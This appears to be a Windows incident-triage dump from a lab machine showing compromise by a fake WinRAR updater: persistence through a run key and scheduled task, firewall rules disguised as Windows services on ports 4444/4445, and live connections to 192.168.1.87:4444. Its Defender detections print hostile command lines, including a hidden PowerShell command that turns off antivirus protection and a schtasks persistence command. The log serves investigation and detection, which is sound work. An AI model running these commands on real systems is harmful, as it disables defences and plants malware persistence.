@@ -1,0 +1,519 @@
+﻿== Clock at start: 2026-12-03 11:31:30.604 Pacific Standard Time
+== Run keys
+-- HKCU:\Software\Microsoft\Windows\CurrentVersion\Run
+
+
+OneDrive                                                 : "C:\Users\Soso\AppData\Local\Microsoft\OneDrive\OneDrive.exe" /background
+MicrosoftEdgeAutoLaunch_73B85AD22B94448E87DEAC59DB4DE8CE : "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --no-startup-window --win-session-start
+WindowsRarUpdate                                         : C:\Users\Soso\AppData\Roaming\Microsoft\Windows\WinRarUpdate.exe
+PSPath                                                   : Microsoft.PowerShell.Core\Registry::HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Run
+PSParentPath                                             : Microsoft.PowerShell.Core\Registry::HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion
+PSChildName                                              : Run
+PSDrive                                                  : HKCU
+PSProvider                                               : Microsoft.PowerShell.Core\Registry
+
+
+
+
+-- HKLM:\Software\Microsoft\Windows\CurrentVersion\Run
+
+
+SecurityHealth : C:\Windows\system32\SecurityHealthSystray.exe
+VBoxTray       : C:\Windows\system32\VBoxTray.exe
+PSPath         : Microsoft.PowerShell.Core\Registry::HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Run
+PSParentPath   : Microsoft.PowerShell.Core\Registry::HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion
+PSChildName    : Run
+PSDrive        : HKLM
+PSProvider     : Microsoft.PowerShell.Core\Registry
+
+
+
+
+-- HKCU:\Software\Microsoft\Windows\CurrentVersion\RunOnce
+
+== Scheduled tasks (non-Microsoft)
+\MicrosoftEdgeUpdateTaskMachineCore state=Ready last=12/3/2026 3:46:46 AM actions=C:\Program Files (x86)\Microsoft\EdgeUpdate\MicrosoftEdgeUpdate.exe /c runlevel=Highest user=SYSTEM
+\MicrosoftEdgeUpdateTaskMachineUA state=Ready last=12/3/2026 11:17:17 AM actions=C:\Program Files (x86)\Microsoft\EdgeUpdate\MicrosoftEdgeUpdate.exe /ua /installsource scheduler runlevel=Highest user=SYSTEM
+\npcapwatchdog state=Ready last=12/3/2026 6:58:58 AM actions=C:\Program Files\Npcap\CheckStatus.bat  runlevel=Limited user=SYSTEM
+\OneDrive Reporting Task-S-1-5-21-3721035922-331111096-2808040260-1001 state=Ready last=12/3/2026 10:38:38 AM actions=%localappdata%\Microsoft\OneDrive\OneDriveStandaloneUpdater.exe /reporting runlevel=Limited user=Soso
+\OneDrive Standalone Update Task-S-1-5-21-3721035922-331111096-2808040260-1001 state=Ready last=12/3/2026 11:30:30 AM actions=%localappdata%\Microsoft\OneDrive\OneDriveStandaloneUpdater.exe  runlevel=Limited user=Soso
+\OneDrive Startup Task-S-1-5-21-3721035922-331111096-2808040260-1001 state=Ready last=12/2/2026 9:08:08 PM actions=C:\Users\Soso\AppData\Local\Microsoft\OneDrive\26.212.1029.0006\OneDriveLauncher.exe /startInstances runlevel=Limited user=Soso
+\User_Feed_Synchronization-{12536913-EBB6-41D6-AF94-69281A899582} state=Ready last=12/3/2026 10:01:01 AM actions=C:\Windows\system32\msfeedssync.exe sync runlevel=Limited user=Soso
+\WindowsRarUpdate state=Ready last=11/30/1999 12:00:00 AM actions=C:\Users\Soso\AppData\Roaming\Microsoft\Windows\WinRarUpdate.exe  runlevel=Highest user=Soso
+== Firewall rules (malware names)
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+WinRAR Application | dir=Inbound action=Allow enabled=True proto=Any lport=Any rport=Any prog=C:\Users\Soso\AppData\Roaming\Microsoft\Windows\WinRarUpdate.exe
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Update Service | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4444 prog=Any
+Windows Update Service | dir=Inbound action=Allow enabled=True proto=TCP lport=4444 rport=Any prog=Any
+Windows Update Service | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4444 prog=Any
+WinRAR Application | dir=Inbound action=Allow enabled=True proto=Any lport=Any rport=Any prog=C:\Users\Soso\AppData\Roaming\Microsoft\Windows\WinRarUpdate.exe
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Update Service | dir=Inbound action=Allow enabled=True proto=TCP lport=4444 rport=Any prog=Any
+WinRAR Application | dir=Inbound action=Allow enabled=True proto=Any lport=Any rport=Any prog=C:\Users\Soso\AppData\Roaming\Microsoft\Windows\WinRarUpdate.exe
+Windows Update Service | dir=Inbound action=Allow enabled=True proto=TCP lport=4444 rport=Any prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Update Service | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4444 prog=Any
+WinRAR Application | dir=Inbound action=Allow enabled=True proto=Any lport=Any rport=Any prog=C:\Users\Soso\AppData\Roaming\Microsoft\Windows\WinRarUpdate.exe
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Update Service | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4444 prog=Any
+Windows Update Service | dir=Inbound action=Allow enabled=True proto=TCP lport=4444 rport=Any prog=Any
+WinRAR Application | dir=Inbound action=Allow enabled=True proto=Any lport=Any rport=Any prog=C:\Users\Soso\AppData\Roaming\Microsoft\Windows\WinRarUpdate.exe
+Windows Update Service | dir=Inbound action=Allow enabled=True proto=TCP lport=4444 rport=Any prog=Any
+Windows Update Service | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4444 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+WinRAR Application | dir=Inbound action=Allow enabled=True proto=Any lport=Any rport=Any prog=C:\Users\Soso\AppData\Roaming\Microsoft\Windows\WinRarUpdate.exe
+Windows Update Service | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4444 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Update Service | dir=Inbound action=Allow enabled=True proto=TCP lport=4444 rport=Any prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Update Service | dir=Inbound action=Allow enabled=True proto=TCP lport=4444 rport=Any prog=Any
+Windows Update Service | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4444 prog=Any
+WinRAR Application | dir=Inbound action=Allow enabled=True proto=Any lport=Any rport=Any prog=C:\Users\Soso\AppData\Roaming\Microsoft\Windows\WinRarUpdate.exe
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+Windows Update Service | dir=Inbound action=Allow enabled=True proto=TCP lport=4444 rport=Any prog=Any
+WinRAR Application | dir=Inbound action=Allow enabled=True proto=Any lport=Any rport=Any prog=C:\Users\Soso\AppData\Roaming\Microsoft\Windows\WinRarUpdate.exe
+Windows Update Service | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4444 prog=Any
+WinRAR Application | dir=Inbound action=Allow enabled=True proto=Any lport=Any rport=Any prog=C:\Users\Soso\AppData\Roaming\Microsoft\Windows\WinRarUpdate.exe
+Windows Update Service | dir=Inbound action=Allow enabled=True proto=TCP lport=4444 rport=Any prog=Any
+Windows Update Service | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4444 prog=Any
+Windows Telemetry | dir=Outbound action=Allow enabled=True proto=TCP lport=Any rport=4445 prog=Any
+== Services (suspicious paths)
+
+== Defender
+
+
+DisableRealtimeMonitoring : True
+DisableIOAVProtection     : False
+DisableScriptScanning     : False
+DisableBehaviorMonitoring : False
+ExclusionPath             : 
+ExclusionProcess          : 
+
+
+
+
+
+
+AMServiceEnabled              : True
+RealTimeProtectionEnabled     : False
+IOAVProtectionEnabled         : False
+BehaviorMonitorEnabled        : False
+IsTamperProtected             : True
+AntivirusSignatureLastUpdated : 12/2/2026 10:15:40 AM
+
+
+
+
+-- threat detections
+
+
+InitialDetectionTime : 12/2/2026 2:44:26 PM
+ThreatID             : 2147741622
+ActionSuccess        : True
+Resources            : regkeyvalue:_hklm\software\microsoft\windows defender\real-time protection\\DisableIOAVProtection
+
+InitialDetectionTime : 11/30/2026 4:04:33 AM
+ThreatID             : 2147742789
+ActionSuccess        : True
+Resources            : file:_C:\Users\Soso\Downloads\Unconfirmed 842027.crdownload ; webfile:_C:\Users\Soso\Downloads\Unconfirmed 842027.crdownload|http://192.168.1.87:8080/WinRAR_Update_v7.01.exe|pid:11096,ProcessStart:134405138690275333
+
+InitialDetectionTime : 12/2/2026 2:06:46 PM
+ThreatID             : 2147735445
+ActionSuccess        : True
+Resources            : CmdLine:_C:\Windows\System32\cmd.exe /c echo ytcyep > \\.\pipe\ytcyep
+
+InitialDetectionTime : 11/30/2026 4:05:46 AM
+ThreatID             : 2147742789
+ActionSuccess        : True
+Resources            : file:_C:\Users\Soso\Downloads\WinRAR_Update_v7.01.exe ; webfile:_C:\Users\Soso\Downloads\WinRAR_Update_v7.01.exe|http://192.168.1.87:8080/WinRAR_Update_v7.01.exe|pid:4820,ProcessStart:134405139430048036
+
+InitialDetectionTime : 12/2/2026 2:03:10 PM
+ThreatID             : 2147735445
+ActionSuccess        : True
+Resources            : CmdLine:_C:\Windows\System32\cmd.exe /c echo mebfvt > \\.\pipe\mebfvt
+
+InitialDetectionTime : 12/2/2026 2:01:40 PM
+ThreatID             : 2147936897
+ActionSuccess        : True
+Resources            : CmdLine:_C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -WindowStyle Hidden -ExecutionPolicy Bypass -Command Set-MpPreference -DisableRealtimeMonitoring $true; Set-MpPreference -DisableIOAVProtection $true; Set-MpPreference -DisableScriptScanning $true
+
+InitialDetectionTime : 11/24/2026 2:01:12 PM
+ThreatID             : 2147742789
+ActionSuccess        : True
+Resources            : file:_C:\Users\Soso\AppData\Roaming\Microsoft\Windows\WinRarUpdate.exe
+
+InitialDetectionTime : 11/28/2026 2:13:02 AM
+ThreatID             : 2147810992
+ActionSuccess        : True
+Resources            : file:_C:\Users\Soso\Downloads\Unconfirmed 929613.crdownload ; webfile:_C:\Users\Soso\Downloads\Unconfirmed 929613.crdownload|http://192.168.1.87:8080/WinRAR_Update_v7.01.exe|pid:6400,ProcessStart:134403343783062810
+
+InitialDetectionTime : 12/2/2026 2:17:36 PM
+ThreatID             : 2147737394
+ActionSuccess        : True
+Resources            : file:_C:\Users\Soso\AppData\Roaming\Microsoft\Windows\WinRarUpdate.exe ; file:_C:\Windows\System32\Tasks\WindowsRarUpdate->(UTF-16LE) ; process:_pid:4248,ProcessStart:134407225029847080 ; process:_pid:5484,ProcessStart:134407225030058417 ; regkey:_HKCU@S-1-5-21-3721035922-331111096-2808040260-1001\SOFTWARE\MICROSOFT\WINDOWS\CURRENTVERSION\RUN\\WindowsRarUpdate ; 
+                       regkey:_HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Schedule\TaskCache\Tasks\{CEC7E099-EDBF-4981-85C7-625E9F4BE1B7} ; regkey:_HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Schedule\TaskCache\Tree\WindowsRarUpdate ; runkey:_HKCU@S-1-5-21-3721035922-331111096-2808040260-1001\SOFTWARE\MICROSOFT\WINDOWS\CURRENTVERSION\RUN\\WindowsRarUpdate ; 
+                       taskscheduler:_C:\Windows\System32\Tasks\WindowsRarUpdate
+
+InitialDetectionTime : 11/28/2026 2:21:12 AM
+ThreatID             : 2147741622
+ActionSuccess        : True
+Resources            : regkeyvalue:_hklm\software\microsoft\windows defender\real-time protection\\DisableIOAVProtection
+
+InitialDetectionTime : 11/30/2026 4:37:58 AM
+ThreatID             : 2147741622
+ActionSuccess        : True
+Resources            : regkeyvalue:_hklm\software\microsoft\windows defender\real-time protection\\DisableIOAVProtection
+
+InitialDetectionTime : 11/25/2026 4:23:29 AM
+ThreatID             : 2147741622
+ActionSuccess        : True
+Resources            : regkeyvalue:_hklm\software\microsoft\windows defender\real-time protection\\DisableIOAVProtection
+
+InitialDetectionTime : 11/28/2026 2:31:30 AM
+ThreatID             : 2147742789
+ActionSuccess        : True
+Resources            : file:_C:\Users\Soso\AppData\Roaming\Microsoft\Windows\WinRarUpdate.exe ; file:_C:\Windows\System32\Tasks\WindowsRarUpdate->(UTF-16LE) ; process:_pid:2504,ProcessStart:134403353841252501 ; regkey:_HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Schedule\TaskCache\Tasks\{B3A64E50-F5EE-479B-B342-A02B7E0C2AC5} ; regkey:_HKLM\SOFTWARE\Microsoft\Windows 
+                       NT\CurrentVersion\Schedule\TaskCache\Tree\WindowsRarUpdate ; taskscheduler:_C:\Windows\System32\Tasks\WindowsRarUpdate
+
+InitialDetectionTime : 12/2/2026 2:09:20 PM
+ThreatID             : 2147735445
+ActionSuccess        : True
+Resources            : CmdLine:_C:\Windows\System32\cmd.exe /c echo rcbgzx > \\.\pipe\rcbgzx
+
+InitialDetectionTime : 11/30/2026 4:04:47 AM
+ThreatID             : 2147742789
+ActionSuccess        : True
+Resources            : file:_C:\Users\Soso\Downloads\WinRAR_Update_v7.01.exe ; webfile:_C:\Users\Soso\Downloads\WinRAR_Update_v7.01.exe|http://192.168.1.87:8080/WinRAR_Update_v7.01.exe|pid:11436,ProcessStart:134405138852719424
+
+InitialDetectionTime : 11/21/2026 10:31:22 AM
+ThreatID             : 2147741622
+ActionSuccess        : True
+Resources            : regkeyvalue:_hklm\software\microsoft\windows defender\real-time protection\\DisableIOAVProtection
+
+InitialDetectionTime : 11/30/2026 4:04:55 AM
+ThreatID             : 2147742789
+ActionSuccess        : True
+Resources            : file:_C:\Users\Soso\Downloads\Unconfirmed 95232.crdownload ; webfile:_C:\Users\Soso\Downloads\Unconfirmed 95232.crdownload|http://192.168.1.87:8080/WinRAR_Update_v7.01.exe|pid:9344,ProcessStart:134405138939817710
+
+InitialDetectionTime : 11/28/2026 2:13:46 AM
+ThreatID             : 2147810992
+ActionSuccess        : True
+Resources            : file:_C:\Users\Soso\Downloads\Unconfirmed 211748.crdownload ; webfile:_C:\Users\Soso\Downloads\Unconfirmed 211748.crdownload|http://192.168.1.87:8080/WinRAR_Update_v7.01.exe|pid:4116,ProcessStart:134403344255758060
+
+InitialDetectionTime : 11/24/2026 2:00:52 PM
+ThreatID             : 2147742789
+ActionSuccess        : True
+Resources            : file:_C:\Users\Soso\AppData\Roaming\Microsoft\Windows\WinRarUpdate.exe ; file:_C:\Windows\System32\Tasks\WindowsRarUpdate->(UTF-16LE) ; regkey:_HKCU@S-1-5-21-3721035922-331111096-2808040260-1001\SOFTWARE\MICROSOFT\WINDOWS\CURRENTVERSION\RUN\\WindowsRarUpdate ; regkey:_HKLM\SOFTWARE\Microsoft\Windows 
+                       NT\CurrentVersion\Schedule\TaskCache\Tasks\{B777F46B-56A5-46D9-AEFA-48F548929785} ; regkey:_HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Schedule\TaskCache\Tree\WindowsRarUpdate ; runkey:_HKCU@S-1-5-21-3721035922-331111096-2808040260-1001\SOFTWARE\MICROSOFT\WINDOWS\CURRENTVERSION\RUN\\WindowsRarUpdate ; taskscheduler:_C:\Windows\System32\Tasks\WindowsRarUpdate
+
+InitialDetectionTime : 11/24/2026 9:50:52 AM
+ThreatID             : 2147726024
+ActionSuccess        : True
+Resources            : file:_C:\Users\Soso\AppData\Local\Temp\VlVXUn.exe ; process:_pid:5648,ProcessStart:134400150816475751 ; process:_pid:6688,ProcessStart:134400150837468089 ; process:_pid:9888,ProcessStart:134400150795953236
+
+InitialDetectionTime : 11/24/2026 2:00:47 PM
+ThreatID             : 2147936897
+ActionSuccess        : True
+Resources            : CmdLine:_C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -WindowStyle Hidden -ExecutionPolicy Bypass -Command Set-MpPreference -DisableRealtimeMonitoring $true; Set-MpPreference -DisableIOAVProtection $true; Set-MpPreference -DisableScriptScanning $true
+
+InitialDetectionTime : 11/18/2026 10:58:37 AM
+ThreatID             : 2147741622
+ActionSuccess        : True
+Resources            : regkeyvalue:_hklm\software\microsoft\windows defender\real-time protection\\DisableIOAVProtection
+
+InitialDetectionTime : 12/2/2026 2:44:26 PM
+ThreatID             : 2147742789
+ActionSuccess        : True
+Resources            : file:_C:\Users\Soso\AppData\Roaming\Microsoft\Windows\WinRarUpdate.exe ; file:_C:\Windows\System32\Tasks\WindowsRarUpdate->(UTF-16LE) ; process:_pid:2000,ProcessStart:134407240461162116 ; process:_pid:3292,ProcessStart:134407240596756151 ; process:_pid:6180,ProcessStart:134407240485125085 ; process:_pid:6896,ProcessStart:134407240531211478 ; 
+                       process:_pid:8076,ProcessStart:134407240579715082 ; regkey:_HKCU@S-1-5-21-3721035922-331111096-2808040260-1001\SOFTWARE\MICROSOFT\WINDOWS\CURRENTVERSION\RUN\\WindowsRarUpdate ; regkey:_HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Schedule\TaskCache\Tasks\{F8C65014-07D5-479B-A5EA-2613B6EDC310} ; regkey:_HKLM\SOFTWARE\Microsoft\Windows 
+                       NT\CurrentVersion\Schedule\TaskCache\Tree\WindowsRarUpdate ; runkey:_HKCU@S-1-5-21-3721035922-331111096-2808040260-1001\SOFTWARE\MICROSOFT\WINDOWS\CURRENTVERSION\RUN\\WindowsRarUpdate ; taskscheduler:_C:\Windows\System32\Tasks\WindowsRarUpdate
+
+InitialDetectionTime : 11/28/2026 2:31:30 AM
+ThreatID             : 2147741622
+ActionSuccess        : True
+Resources            : regkeyvalue:_hklm\software\microsoft\windows defender\real-time protection\\DisableIOAVProtection
+
+InitialDetectionTime : 11/28/2026 2:14:11 AM
+ThreatID             : 2147810992
+ActionSuccess        : True
+Resources            : file:_C:\Users\Soso\Downloads\Unconfirmed 573954.crdownload ; webfile:_C:\Users\Soso\Downloads\Unconfirmed 573954.crdownload|http://192.168.1.87:8080/WinRAR_Update_v7.01.exe|pid:5228,ProcessStart:134403344488164624
+
+InitialDetectionTime : 12/3/2026 1:52:43 AM
+ThreatID             : 2147519003
+ActionSuccess        : True
+Resources            : file:_C:\Users\Soso\Downloads\eicar_test.txt
+
+InitialDetectionTime : 11/28/2026 1:35:42 PM
+ThreatID             : 2147742789
+ActionSuccess        : True
+Resources            : file:_C:\Users\Soso\AppData\Roaming\Microsoft\Windows\WinRarUpdate.exe ; file:_C:\Windows\System32\Tasks\WindowsRarUpdate->(UTF-16LE) ; process:_pid:712,ProcessStart:134403412330908662 ; process:_pid:9076,ProcessStart:134403412245166321 ; regkey:_HKCU@S-1-5-21-3721035922-331111096-2808040260-1001\SOFTWARE\MICROSOFT\WINDOWS\CURRENTVERSION\RUN\\WindowsRarUpdate ; 
+                       regkey:_HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Schedule\TaskCache\Tasks\{DBABD492-F158-4F57-B238-0BFF5D4EA5CF} ; regkey:_HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Schedule\TaskCache\Tree\WindowsRarUpdate ; runkey:_HKCU@S-1-5-21-3721035922-331111096-2808040260-1001\SOFTWARE\MICROSOFT\WINDOWS\CURRENTVERSION\RUN\\WindowsRarUpdate ; 
+                       taskscheduler:_C:\Windows\System32\Tasks\WindowsRarUpdate
+
+InitialDetectionTime : 11/28/2026 1:35:42 PM
+ThreatID             : 2147741622
+ActionSuccess        : True
+Resources            : regkeyvalue:_hklm\software\microsoft\windows defender\real-time protection\\DisableIOAVProtection
+
+InitialDetectionTime : 11/28/2026 2:14:37 AM
+ThreatID             : 2147810992
+ActionSuccess        : True
+Resources            : file:_C:\Users\Soso\Downloads\WinRAR_Update_v7.01 (2).exe ; webfile:_C:\Users\Soso\Downloads\WinRAR_Update_v7.01 (2).exe|http://192.168.1.87:8080/WinRAR_Update_v7.01.exe|pid:8960,ProcessStart:134403344758891976
+
+InitialDetectionTime : 11/30/2026 4:37:58 AM
+ThreatID             : 2147742789
+ActionSuccess        : True
+Resources            : file:_C:\Users\Soso\AppData\Roaming\Microsoft\Windows\WinRarUpdate.exe ; file:_C:\Windows\System32\Tasks\WindowsRarUpdate->(UTF-16LE) ; process:_pid:11200,ProcessStart:134405141977858868 ; process:_pid:11712,ProcessStart:134405142046649519 ; process:_pid:652,ProcessStart:134405142170531998 ; 
+                       regkey:_HKCU@S-1-5-21-3721035922-331111096-2808040260-1001\SOFTWARE\MICROSOFT\WINDOWS\CURRENTVERSION\RUN\\WindowsRarUpdate ; regkey:_HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Schedule\TaskCache\Tasks\{67AD7AF8-9EEA-493F-851C-DBA2E7B5AC7F} ; regkey:_HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Schedule\TaskCache\Tree\WindowsRarUpdate ; 
+                       runkey:_HKCU@S-1-5-21-3721035922-331111096-2808040260-1001\SOFTWARE\MICROSOFT\WINDOWS\CURRENTVERSION\RUN\\WindowsRarUpdate ; taskscheduler:_C:\Windows\System32\Tasks\WindowsRarUpdate
+
+InitialDetectionTime : 12/2/2026 2:26:31 PM
+ThreatID             : 2147737394
+ActionSuccess        : True
+Resources            : file:_C:\Users\Soso\Downloads\WinRAR_Update_v7.01.exe ; webfile:_C:\Users\Soso\Downloads\WinRAR_Update_v7.01.exe|http://192.168.1.87:8080/WinRAR_Update_v7.01.exe|pid:9196,ProcessStart:134407239894906217
+
+InitialDetectionTime : 11/28/2026 2:13:36 AM
+ThreatID             : 2147810992
+ActionSuccess        : True
+Resources            : file:_C:\Users\Soso\Downloads\WinRAR_Update_v7.01 (2).exe ; webfile:_C:\Users\Soso\Downloads\WinRAR_Update_v7.01 (2).exe|http://192.168.1.87:8080/WinRAR_Update_v7.01.exe|pid:9108,ProcessStart:134403344140160258
+
+InitialDetectionTime : 12/2/2026 2:01:45 PM
+ThreatID             : 2147981340
+ActionSuccess        : True
+Resources            : CmdLine:_C:\Windows\System32\schtasks.exe /create /tn WindowsRarUpdate /tr C:\Users\Soso\AppData\Roaming\Microsoft\Windows\WinRarUpdate.exe /sc onlogon /rl HIGHEST /
+
+InitialDetectionTime : 11/30/2026 4:05:28 AM
+ThreatID             : 2147742789
+ActionSuccess        : True
+Resources            : file:_C:\Users\Soso\Downloads\WinRAR_Update_v7.01.exe ; webfile:_C:\Users\Soso\Downloads\WinRAR_Update_v7.01.exe|http://192.168.1.87:8080/WinRAR_Update_v7.01.exe|pid:4652,ProcessStart:134405139265665433
+
+
+
+
+== Network now (192.168.x)
+192.168.1.152:51542 -> 192.168.1.187:9997 Established pid=2192 C:\Program Files\SplunkUniversalForwarder\bin\splunkd.exe
+192.168.1.152:51539 -> 192.168.1.187:9997 TimeWait pid=0 
+192.168.1.152:51534 -> 192.168.1.187:9997 TimeWait pid=0 
+192.168.1.152:51528 -> 192.168.1.187:9997 TimeWait pid=0 
+192.168.1.152:51525 -> 192.168.1.187:9997 TimeWait pid=0 
+192.168.1.152:51159 -> 192.168.1.87:4444 Established pid=4680 C:\Users\Soso\AppData\Roaming\Microsoft\Windows\WinRarUpdate.exe
+192.168.1.152:51158 -> 192.168.1.87:4444 Established pid=9624 C:\Users\Soso\AppData\Roaming\Microsoft\Windows\WinRarUpdate.exe
+192.168.1.152:51148 -> 192.168.1.87:8025 Established pid=6056 C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe
+192.168.1.152:51142 -> 192.168.1.87:8025 Established pid=6056 C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe
+192.168.1.152:51141 -> 192.168.1.87:8025 Established pid=6056 C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe
+192.168.1.152:51140 -> 192.168.1.87:8025 Established pid=6056 C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe
+192.168.1.152:51139 -> 192.168.1.87:8025 Established pid=6056 C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe
+192.168.1.152:51137 -> 192.168.1.87:8025 Established pid=6056 C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe
+192.168.1.152:51136 -> 192.168.1.87:8025 Established pid=6056 C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe
+== Processes of interest
+
+
+ProcessId       : 6008
+ParentProcessId : 4272
+Name            : OneDrive.exe
+CreationDate    : 12/2/2026 8:59:36 PM
+ExecutablePath  : C:\Users\Soso\AppData\Local\Microsoft\OneDrive\OneDrive.exe
+CommandLine     : "C:\Users\Soso\AppData\Local\Microsoft\OneDrive\OneDrive.exe" /background
+
+ProcessId       : 10228
+ParentProcessId : 4272
+Name            : powershell.exe
+CreationDate    : 12/3/2026 1:33:47 AM
+ExecutablePath  : C:\Windows\system32\WindowsPowerShell\v1.0\PowerShell.exe
+CommandLine     : "C:\Windows\system32\WindowsPowerShell\v1.0\PowerShell.exe" 
+
+ProcessId       : 4636
+ParentProcessId : 10228
+Name            : powershell.exe
+CreationDate    : 12/3/2026 1:40:39 AM
+ExecutablePath  : C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
